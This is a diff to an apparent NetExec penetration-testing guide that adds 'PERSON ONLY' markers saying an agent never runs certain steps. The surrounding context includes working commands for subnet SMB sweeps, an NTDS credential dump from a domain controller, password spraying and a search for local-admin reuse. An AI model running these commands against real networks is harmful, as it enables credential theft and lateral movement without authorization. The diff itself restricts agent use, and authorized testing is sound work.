@@ -26,6 +26,8 @@ git clone https://github.com/Pennyw0rth/NetExec && cd NetExec && pipx install .
 ```
 
 ## 2. Protocol auth sweep
+
+PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 ```bash
 # Test creds across a subnet — single SMB null bind sweep
 nxc smb 10.0.0.0/24
@@ -86,6 +88,8 @@ nxc smb $DC -u administrator -p $PW --ntds drsuapi
 ```
 
 ### 3.7 Password spray (with lockout protection)
+
+PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 ```bash
 nxc smb $DC --users users.txt -p 'Spring2024!' --threads 1 --jitter 30
 ```
@@ -120,6 +124,7 @@ nxc default (smb) > creds
 
 ## 6. PoC framing
 ```bash
+# PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 # Confirm sweep — find local-admin reuse
 nxc smb 10.0.0.0/24 -u alice -p $PW --local-auth | grep '(Pwn3d!)'
 # Each (Pwn3d!) = local admin = lateral pivot target
